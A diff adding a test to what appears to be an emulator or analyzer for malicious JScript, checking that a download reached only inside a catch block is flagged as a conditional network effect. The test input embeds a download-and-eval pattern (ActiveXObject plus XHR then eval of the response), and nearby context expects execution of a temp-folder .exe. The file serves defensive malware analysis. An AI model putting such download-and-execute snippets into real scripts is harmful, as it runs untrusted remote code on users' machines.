@@ -339,3 +339,10 @@ test('COM converts a string handed to a number or a boolean parameter', () => {
   const { r } = run(src);
   assert.equal(r.effects.find(e => e.kind === 'exec').args[0], '%TMP%\\a.exe');
 });
+
+test('a call that reaches outside may throw: the catch that holds the download runs, as a branch', () => {
+  const src = "var f = new ActiveXObject('Scripting.FileSystemObject'); try { f.GetFile('C:\\\\marker.txt'); } catch (e) { " + XHR + " eval(x.responseText); }";
+  const { r, said } = run(src);
+  assert.equal(r.effects.find(e => e.kind === 'net').when, 'may');
+  assert.equal(said.length, 1);
+});
